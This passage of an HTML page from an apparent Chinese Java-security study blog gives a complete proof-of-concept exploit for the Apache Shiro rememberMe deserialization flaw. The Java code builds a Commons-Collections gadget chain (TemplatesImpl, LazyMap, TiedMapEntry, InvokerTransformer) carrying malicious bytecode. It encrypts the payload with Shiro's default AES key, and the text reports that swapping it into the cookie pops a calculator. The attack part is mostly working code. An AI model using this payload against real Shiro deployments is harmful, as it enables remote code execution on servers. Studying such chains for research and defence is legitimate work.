+import com.sun.org.apache.bcel.internal.classfile.JavaClass;
+import com.sun.org.apache.xalan.internal.xsltc.trax.TemplatesImpl;
+import com.sun.org.apache.xalan.internal.xsltc.trax.TransformerFactoryImpl;
+import org.apache.commons.collections.Transformer;
+import org.apache.commons.collections.functors.ChainedTransformer;
+import org.apache.commons.collections.functors.ConstantTransformer;
+import org.apache.commons.collections.functors.InvokerTransformer;
+import org.apache.commons.collections.keyvalue.TiedMapEntry;
+import org.apache.commons.collections.map.LazyMap;
+import org.apache.shiro.crypto.AesCipherService;
+import org.apache.shiro.util.ByteSource;
+
+import java.lang.reflect.Field;
+import java.util.Base64;
+import java.util.HashMap;
+import java.util.Map;
+import java.util.Set;
+
+public class Test {
+
+    public static void main(String[] args) throws Exception {
+
+        TemplatesImpl templates = new TemplatesImpl();
+        setValue(templates, &quot;_name&quot;, &quot;test&quot;);
+        setValue(templates, &quot;_tfactory&quot;, new TransformerFactoryImpl());
+        JavaClass calc = new ClassParser(Calc.class.getResourceAsStream(&quot;Calc.class&quot;), &quot;Calc&quot;).parse();
+        byte[][] byteCodes = {calc.getBytes()};
+        setValue(templates, &quot;_bytecodes&quot;, byteCodes);
+
+        InvokerTransformer invokerTransformer = new InvokerTransformer(&quot;newTransformer&quot;, null, null);
+//        invokerTransformer.transform(templates);
+        HashMap&lt;Object, Object&gt; map1 = new HashMap&lt;&gt;();
+        //现将factory赋值为无害Transformer，防止提前触发
+        Map lazyMap = LazyMap.decorate(map1, new ConstantTransformer(&quot;test&quot;));
+        TiedMapEntry tiedMapEntry = new TiedMapEntry(lazyMap, templates);
+        HashMap&lt;Object, Object&gt; map2 = new HashMap&lt;&gt;();
+        map2.put(tiedMapEntry, &quot;test&quot;);
+        lazyMap.clear();
+        setValue(lazyMap, &quot;factory&quot;,invokerTransformer);
+        String payload = ccTest.serial(map2);
+//        ccTest.unserial(payload);
+
+        AesCipherService aes = new AesCipherService();
+        byte[] bytes = Base64.getDecoder().decode(payload);
+        byte[] key = Base64.getDecoder().decode(&quot;kPH+bIxk5D2deZiIxcaaaA==&quot;);
+        ByteSource encrypt = aes.encrypt(bytes, key);
+        System.out.println(encrypt);
+
+    }
+
+    private static void setValue(Object o, String fieldName, Object value) throws Exception {
+        Class&lt;?&gt; clazz = o.getClass();
+        Field field = clazz.getDeclaredField(fieldName);
+        field.setAccessible(true);
+        field.set(o, value);
+    }
+}</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1774164920514-c117f9df-54b9-4a2b-bda5-6d51f9f54f27.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>覆盖之前的rememberMe，成功弹出计算器</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1774165109473-13a01fb8-7e99-40cb-b4d9-38d14b54d5d7.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1774165050903-bb070c90-0871-4b64-ab41-6026645eebfe.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+  </div>
+  <div class="pager"><a class="pager-item prev" href="amrngsvfiegu1qmz.html"><span>← 更新一篇</span><b>Struts2 s2-001漏洞</b></a><a class="pager-item next" href="bkz8t3ghppto05is.html"><span>更早一篇 →</span><b>RASP从0到1</b></a></div>
+</article>
+<aside class="toc-wrap"><div class="toc" id="toc"><p class="toc-title">本页目录</p><ul><li class="toc-l2"><a href="#shiro环境配置">shiro环境配置</a></li><li class="toc-l2"><a href="#poc依赖">POC依赖</a></li><li class="toc-l2"><a href="#解密过程">解密过程</a></li><li class="toc-l3"><a href="#ltfont-stylecolor080808background-colorffffffgtdecrypt解密ltfontgt">&amp;lt;font style=&quot;color:#080808;background-color:#ffffff;&quot;&amp;gt;decrypt解密&amp;lt;/font&amp;gt;</a></li><li class="toc-l3"><a href="#ltfont-stylecolor080808background-colorffffffgtdeserialize反序列化ltfontgt">&amp;lt;font style=&quot;color:#080808;background-color:#ffffff;&quot;&amp;gt;deserialize反序列化&amp;lt;/font&amp;gt;</a></li><li class="toc-l2"><a href="#加密过程">加密过程</a></li><li class="toc-l2"><a href="#urldns链利用">URLDNS链利用</a></li><li class="toc-l2"><a href="#cc2结合cc6链利用">cc2结合cc6链利用</a></li><li class="toc-l3"><a href="#利用链分析">利用链分析</a></li><li class="toc-l3"><a href="#ltfont-stylecolor080808background-colorffffffgt构造无数组反序列化链ltfontgt">&amp;lt;font style=&quot;color:#080808;background-color:#ffffff;&quot;&amp;gt;构造无数组反序列化链&amp;lt;/font&amp;gt;</a></li><li class="toc-l3"><a href="#完整poc">完整POC</a></li></ul><a class="toc-top" href="#top">↑ 回到顶部</a></div></aside>
+</main>
+<footer class="footer">
+  <div class="footer-wave" aria-hidden="true">
+    <svg viewBox="0 0 1440 60" preserveAspectRatio="none"><path d="M0,32 C240,4 420,56 700,34 C960,14 1180,54 1440,26 L1440,60 L0,60 Z"/></svg>
+  </div>
+  <div class="footer-inner">
+    <div class="footer-brand">
+      <span class="brand-mark"><svg viewBox="0 0 32 32" width="26" height="26" aria-hidden="true"><defs><linearGradient id="lg" x1="0" y1="0" x2="1" y2="1"><stop offset="0" stop-color="#3aa9f0"/><stop offset="1" stop-color="#ff7fb0"/></linearGradient></defs><path d="M9.2 14 7.4 7.2l6.4 3.6zM22.8 14l1.8-6.8-6.4 3.6z" fill="url(#lg)"/><path d="M16 10.6c-4.8 0-7.9 3.2-7.9 7.3 0 4 3.5 6.7 7.9 6.7s7.9-2.7 7.9-6.7c0-4.1-3.1-7.3-7.9-7.3z" fill="url(#lg)"/><circle cx="13.1" cy="17.6" r="2.2" fill="#fff"/><circle cx="18.9" cy="17.6" r="2.2" fill="#fff"/><circle cx="13.1" cy="18.1" r="1.1" fill="#161d33"/><circle cx="18.9" cy="18.1" r="1.1" fill="#161d33"/><path d="M16 20.6l.9 1.1-.9 1.1-.9-1.1z" fill="#fff"/></svg></span>
+      <div><b>月笔记</b><p>moon 的 Java 安全学习笔记：反序列化、利用链、代码审计、内存马、RASP 与 Web 安全实战。</p></div>
+    </div>
+    <div class="footer-links">
+      <a href="../notes/index.html">全部笔记</a>
+      <a href="../about.html">关于本站</a>
+      <a href="https://www.yuque.com/jiangyueshi-xoot8/eptvim" target="_blank" rel="noopener noreferrer">语雀原站 ↗</a>
+      <a href="../feed.xml">RSS</a>
+    </div>
+    <p class="footer-meta">© 2026 moon · 由 <code>build.py</code> 生成 · 笔记同步自语雀</p>
+  </div>
+  <div class="footer-cat" aria-hidden="true">
+  <svg viewBox="0 0 132 104">
+    <defs>
+      <linearGradient id="fcf" x1="0" y1="0" x2="0.8" y2="1">
+        <stop offset="0" stop-color="#2b3155"/><stop offset="1" stop-color="#12162c"/>
+      </linearGradient>
+    </defs>
+    <path d="M36 46 27 14l26 12z" fill="url(#fcf)"/>
+    <path d="M96 46 105 14 79 26z" fill="url(#fcf)"/>
+    <path d="M38 43 33 22l18 9z" fill="#ff9cc0"/>
+    <path d="M94 43 99 22 81 31z" fill="#ff9cc0"/>
+    <path d="M66 26c-24 0-41 17-41 38 0 21 18 34 41 34s41-13 41-34c0-21-17-38-41-38z" fill="url(#fcf)"/>
+    <g class="fc-eyes">
+      <ellipse cx="49" cy="60" rx="10.5" ry="11.5" fill="#fff"/>
+      <ellipse cx="83" cy="60" rx="10.5" ry="11.5" fill="#fff"/>
+      <ellipse cx="49" cy="62" rx="6.4" ry="7.4" fill="#1b2038"/>
+      <ellipse cx="83" cy="62" rx="6.4" ry="7.4" fill="#1b2038"/>
+      <circle cx="51.6" cy="57.4" r="2.3" fill="#dff4ff"/>
+      <circle cx="85.6" cy="57.4" r="2.3" fill="#dff4ff"/>
+    </g>
+    <circle cx="31" cy="76" r="6" fill="#ff8fc0" opacity=".45"/>
+    <circle cx="101" cy="76" r="6" fill="#ff8fc0" opacity=".45"/>
+    <path d="M66 74l4.2 3.6-4.2 3.6-4.2-3.6z" fill="#ff7fb0"/>
+    <path d="M28 68H16M30 76l-11 3M104 68h12M102 76l11 3" fill="none" stroke="#4a5074" stroke-width="2" stroke-linecap="round"/>
+    <ellipse cx="50" cy="97" rx="12" ry="6" fill="#1a1f39"/>
+    <ellipse cx="82" cy="97" rx="12" ry="6" fill="#1a1f39"/>
+  </svg>
+</div>
+</footer>
+<button class="to-top" id="toTop" type="button" aria-label="回到顶部">↑</button>
+<div class="search-modal" id="searchModal" hidden>
+  <div class="sm-backdrop" data-search-close></div>
+  <div class="sm-panel" role="dialog" aria-modal="true" aria-label="站内搜索">
+    <div class="sm-input-row">
+      <span class="sm-icon"><svg viewBox="0 0 24 24" width="18" height="18" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round"><circle cx="11" cy="11" r="6.5"/><path d="M16 16l4 4"/></svg></span>
+      <input id="searchInput" type="text" placeholder="搜索标题、分类或正文…" autocomplete="off" spellcheck="false">
+      <kbd>Esc</kbd>
+    </div>
+    <div class="sm-results" id="searchResults"></div>
+    <div class="sm-foot"><span><kbd>↑</kbd><kbd>↓</kbd> 选择</span><span><kbd>Enter</kbd> 打开</span><span id="searchHint">全文检索</span></div>
+  </div>
+</div>
+<script src="../assets/app.js" defer></script>
+</body>
+</html>
